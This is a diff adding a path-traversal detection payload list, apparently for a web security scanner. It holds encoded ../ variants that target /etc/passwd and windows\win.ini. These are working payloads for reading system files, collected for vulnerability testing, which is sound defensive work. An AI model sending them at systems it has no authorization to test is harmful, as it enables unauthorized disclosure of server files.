@@ -1,0 +1,17 @@
+#! name: path-traversal-detect
+#! description: Encodings of ../ towards /etc/passwd and win.ini. Read-only. Use encoding raw in URL paths so the encodings reach the server as written.
+#! tags: detect, starter, traversal
+../../../../etc/passwd
+../../../../../../../../etc/passwd
+..%2f..%2f..%2f..%2fetc%2fpasswd
+%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+..%252f..%252f..%252f..%252fetc%252fpasswd
+....//....//....//....//etc/passwd
+..;/..;/..;/..;/etc/passwd
+../../../../etc/passwd%00
+..%c0%af..%c0%af..%c0%afetc%c0%afpasswd
+/etc/passwd
+file:///etc/passwd
+..\..\..\..\windows\win.ini
+..%5c..%5c..%5c..%5cwindows%5cwin.ini
+C:\windows\win.ini
